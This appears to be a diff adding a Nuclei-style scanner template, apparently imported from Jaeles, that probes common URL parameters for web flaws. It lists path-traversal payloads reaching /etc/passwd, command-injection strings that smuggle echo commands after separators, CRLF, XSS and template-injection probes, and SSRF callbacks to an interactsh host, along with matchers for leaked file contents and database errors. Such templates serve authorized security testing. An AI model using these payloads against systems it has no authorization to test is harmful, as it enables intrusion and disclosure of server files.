@@ -1,0 +1,80 @@
+id: jaeles-errors-vulns-01
+name: Errors and Vulnerabilities Detection
+author: Gocha Okradze
+severity: critical
+tags:
+- common
+- jaeles
+info:
+  imported-from: jaeles
+requests:
+- method: GET
+  path:
+  - /?id={{payload}}
+  - /?q={{payload}}
+  - /?url={{payload}}
+  - /?page={{payload}}
+  - /?file={{payload}}
+  - /?path={{payload}}
+  - /?search={{payload}}
+  - /?redirect={{payload}}
+  - /?next={{payload}}
+  - /?lang={{payload}}
+  - /{{payload}}
+  attack: batteringram
+  payloads:
+    payload:
+    - http://{{interactsh-url}}/ssrf.txt
+    - '{{interactsh-url}}'
+    - '''"'
+    - '`'
+    - '%'
+    - \
+    - '{{156687*2}}'
+    - '%00'
+    - abc.txt
+    - '%0D%0aSet-Cookie:crlf=inject'
+    - select 1--xss<xssHere>aaa
+    - '"-confirm`1`-"'
+    - '''-confirm`1`-'''
+    - ../../../../../../../../../../../../../../../../../etc/passwd
+    - .\\./.\\./.\\./.\\./.\\./.\\./etc/passwd
+    - ../../../../../../../../../../../../../../../../../../../../../../etc/passwd%00
+    - ../../../../../../../../../../etc/passwd{{
+    - '%00../../../../../../etc/passwd'
+    - ..%252F..%252F..%252F..%252Fetc%252fpasswd
+    - /%25%5c..%25%5c..%25%5c..%25%5c..%25%5c..%25%5c..%25%5c..%25%5c..%25%5c..%25%5c..%25%5c..%25%5c..%25%5c..%25%5c..%00
+    - ..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2Fetc%2Fpasswd
+    - /%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/etc/passwd
+    - /..%c0%af../..%c0%af../..%c0%af../..%c0%af../..%c0%af../..%c0%af../etc/passwd
+    - echo%20AGIYMZ$((282037%2B31337))$(echo%20AGIYMZ)AGIYMZ
+    - '%20echo%20TDJHRY$((282037%2B31337))$(echo%20TDJHRY)TDJHRY'
+    - ;echo%20MPCSBG$((282037%2B31337))$(echo%20MPCSBG)MPCSBG
+    - '&echo%20NWMZCF$((282037%2B31337))$(echo%20NWMZCF)NWMZCF'
+    - '|echo%20TJEGSE$((282037%2B31337))$(echo%20TJEGSE)TJEGSE'
+    - '||echo%20ANSBHE$((282037%2B31337))$(echo%20ANSBHE)ANSBHE'
+    - '&&echo%20PVJXOS$((282037%2B31337)$(echo%20PVJXOS)PVJXOS'
+    - '%0aecho%20VVIEOJ$((282037%2B31337))$(echo%20VVIEOJ)VVIEOJ'
+    - '%3Becho%20SRPJET$((282037%2B31337))$(echo%20SRPJET)SRPJET'
+    - '%26echo%20NQPWBV$((282037%2B31337))$(echo%20NQPWBV)NQPWBV'
+    - '%26%26echo%20QOZRFB$((282037%2B31337)$(echo%20QOZRFB)QOZRFB'
+    - '%7Cecho%20IRODNG$((282037%2B31337))$(echo%20IRODNG)IRODNG'
+    - '%7C%7Cecho%20KRCSNE$((282037%2B31337))$(echo%20KRCSNE)KRCSNE'
+  redirects: false
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - '(((contains(header, "root:x") || contains(body, "root:x")) || (contains(header, "/bin/bash") || contains(body, "/bin/bash"))) || (contains(header, "for 16-bit app support") || contains(body, "for 16-bit app support")) || (contains(header, "boot loader") || contains(body, "boot loader")) || (contains(header, "ssrfhere") || contains(body, "ssrfhere")) || (contains(header, "<xssHere>") || contains(body, "<xssHere>")) || ((contains(header, "''-confirm`1`-''") || contains(body, "''-confirm`1`-''")) || (contains(header, "\"-confirm`1`-\"") || contains(body, "\"-confirm`1`-\""))) || contains(header, "set-cookie: crlf=inject") || (contains(header, "&lt;/font&gt;&lt;font face=\"Arial\" size=2&gt;") || contains(body, "&lt;/font&gt;&lt;font face=\"Arial\" size=2&gt;")) || (contains(header, "A syntax error has occurred") || contains(body, "A syntax error has occurred")) || (contains(header, "Active Server Pages error") || contains(body, "Active Server Pages error")) || (contains(header, "ADODB.Field
+      error") || contains(body, "ADODB.Field error")) || (contains(header, "An illegal character has been found in the statement") || contains(body, "An illegal character has been found in the statement")) || (contains(header, "An unexpected token \"END-OF-STATEMENT\" was found") || contains(body, "An unexpected token \"END-OF-STATEMENT\" was found")) || (contains(header, "ASP.NET is configured to show verbose error messages") || contains(body, "ASP.NET is configured to show verbose error messages")) || (contains(header, "ASP.NET_SessionId") || contains(body, "ASP.NET_SessionId")) || (contains(header, "Can''t connect to local") || contains(body, "Can''t connect to local")) || (contains(header, "CLI Driver") || contains(body, "CLI Driver")) || (contains(header, "Custom Error Message") || contains(body, "Custom Error Message")) || (contains(header, "data source=") || contains(body, "data source=")) || (contains(header, "database error") || contains(body, "database error")) || (contains(header,
+      "DB2 Driver") || contains(body, "DB2 Driver")) || (contains(header, "DB2 Error") || contains(body, "DB2 Error")) || (contains(header, "DB2 ODBC") || contains(body, "DB2 ODBC")) || (contains(header, "detected an internal error") || contains(body, "detected an internal error")) || (contains(header, "detected an internal error [IBM][CLI Driver][DB2/6000]") || contains(body, "detected an internal error [IBM][CLI Driver][DB2/6000]")) || (contains(header, "Died at") || contains(body, "Died at")) || (contains(header, "Disallowed Parent Path") || contains(body, "Disallowed Parent Path")) || (contains(header, "Error converting data type varchar to numeric") || contains(body, "Error converting data type varchar to numeric")) || (contains(header, "Error Diagnostic Information") || contains(body, "Error Diagnostic Information")) || (contains(header, "Error Message : Error loading required libraries.") || contains(body, "Error Message : Error loading required libraries.")) || (contains(header,
+      "Error Report") || contains(body, "Error Report")) || (contains(header, "Fatal error") || contains(body, "Fatal error")) || (contains(header, "include_path") || contains(body, "include_path")) || (contains(header, "Incorrect syntax near") || contains(body, "Incorrect syntax near")) || (contains(header, "Index of") || contains(body, "Index of")) || (contains(header, "Internal Server Error") || contains(body, "Internal Server Error")) || (contains(header, "Invalid Path Character") || contains(body, "Invalid Path Character")) || (contains(header, "Invalid procedure call or argument") || contains(body, "Invalid procedure call or argument")) || (contains(header, "invalid query") || contains(body, "invalid query")) || (contains(header, "Invision Power Board Database Error") || contains(body, "Invision Power Board Database Error")) || (contains(header, "is not allowed to access") || contains(body, "is not allowed to access")) || (contains(header, "JDBC Driver") || contains(body, "JDBC Driver"))
+      || (contains(header, "JDBC Error") || contains(body, "JDBC Error")) || (contains(header, "JDBC MySQL") || contains(body, "JDBC MySQL")) || (contains(header, "JDBC Oracle") || contains(body, "JDBC Oracle")) || (contains(header, "JDBC SQL") || contains(body, "JDBC SQL")) || (contains(header, "Microsoft OLE DB Provider for ODBC Drivers") || contains(body, "Microsoft OLE DB Provider for ODBC Drivers")) || (contains(header, "Microsoft VBScript compilation error") || contains(body, "Microsoft VBScript compilation error")) || (contains(header, "Microsoft VBScript error") || contains(body, "Microsoft VBScript error")) || (contains(header, "missing expression") || contains(body, "missing expression")) || (contains(header, "mix of collations") || contains(body, "mix of collations")) || (contains(header, "MySQL Driver") || contains(body, "MySQL Driver")) || (contains(header, "mysql error") || contains(body, "mysql error")) || (contains(header, "MySQL Error") || contains(body, "MySQL Error"))
+      || (contains(header, "mySQL error with query") || contains(body, "mySQL error with query")) || (contains(header, "MySQL ODBC") || contains(body, "MySQL ODBC")) || (contains(header, "ODBC DB2") || contains(body, "ODBC DB2")) || (contains(header, "ODBC Driver") || contains(body, "ODBC Driver")) || (contains(header, "ODBC Error") || contains(body, "ODBC Error")) || (contains(header, "ODBC Microsoft Access") || contains(body, "ODBC Microsoft Access")) || (contains(header, "ODBC Oracle") || contains(body, "ODBC Oracle")) || (contains(header, "ODBC SQL") || contains(body, "ODBC SQL")) || (contains(header, "ODBC SQL Server") || contains(body, "ODBC SQL Server")) || (contains(header, "OLE/DB provider returned message") || contains(body, "OLE/DB provider returned message")) || (contains(header, "on line") || contains(body, "on line")) || (contains(header, "on MySQL result index") || contains(body, "on MySQL result index")) || (contains(header, "ORA-0") || contains(body, "ORA-0")) || (contains(header,
+      "ORA-1") || contains(body, "ORA-1")) || (contains(header, "Oracle DB2") || contains(body, "Oracle DB2")) || (contains(header, "Oracle Driver") || contains(body, "Oracle Driver")) || (contains(header, "Oracle Error") || contains(body, "Oracle Error")) || (contains(header, "Oracle ODBC") || contains(body, "Oracle ODBC")) || (contains(header, "Parent Directory") || contains(body, "Parent Directory")) || (contains(header, "Permission denied: ''GetObject''") || contains(body, "Permission denied: ''GetObject''")) || (contains(header, "PHP Error") || contains(body, "PHP Error")) || (contains(header, "PHP Parse error") || contains(body, "PHP Parse error")) || (contains(header, "PHP Warning") || contains(body, "PHP Warning")) || (contains(header, "PostgreSQL query failed: ERROR: parser: parse error") || contains(body, "PostgreSQL query failed: ERROR: parser: parse error")) || (contains(header, "server at") || contains(body, "server at")) || (contains(header, "server object error") || contains(body,
+      "server object error")) || (contains(header, "SQL command not properly ended") || contains(body, "SQL command not properly ended")) || (contains(header, "SQL Server Driver") || contains(body, "SQL Server Driver")) || (contains(header, "SQL Server Driver][SQL Server") || contains(body, "SQL Server Driver][SQL Server")) || (contains(header, "SQLException") || contains(body, "SQLException")) || (contains(header, "supplied argument is not a valid MySQL result resource") || contains(body, "supplied argument is not a valid MySQL result resource")) || (contains(header, "Supplied argument is not a valid PostgreSQL result") || contains(body, "Supplied argument is not a valid PostgreSQL result")) || (contains(header, "Syntax error in query expression") || contains(body, "Syntax error in query expression")) || (contains(header, "The error occurred in") || contains(body, "The error occurred in")) || (contains(header, "The script whose uid is") || contains(body, "The script whose uid is")) || (contains(header,
+      "Type mismatch") || contains(body, "Type mismatch")) || (contains(header, "Unable to jump to row") || contains(body, "Unable to jump to row")) || (contains(header, "Unclosed quotation mark before the character string") || contains(body, "Unclosed quotation mark before the character string")) || (contains(header, "unexpected end of SQL command") || contains(body, "unexpected end of SQL command")) || (contains(header, "unexpected error") || contains(body, "unexpected error")) || (contains(header, "Unterminated string constant") || contains(body, "Unterminated string constant")) || (contains(header, "Warning: Cannot modify header information - headers already sent") || contains(body, "Warning: Cannot modify header information - headers already sent")) || (contains(header, "Warning: mysql_query") || contains(body, "Warning: mysql_query")) || (contains(header, "Warning: mysql_query()") || contains(body, "Warning: mysql_query()")) || (contains(header, "Warning: pg_connect") || contains(body,
+      "Warning: pg_connect")) || (contains(header, "Warning: pg_connect(): Unable to connect to PostgreSQL server: FATAL") || contains(body, "Warning: pg_connect(): Unable to connect to PostgreSQL server: FATAL")) || (contains(header, "Warning: Supplied argument is not a valid File-Handle resource in") || contains(body, "Warning: Supplied argument is not a valid File-Handle resource in")) || (contains(header, "You have an error in your SQL syntax") || contains(body, "You have an error in your SQL syntax")) || (contains(header, "313374") || contains(body, "313374")))'
+  - type: dsl
+    dsl:
+    - contains(interactsh_protocol, "http")
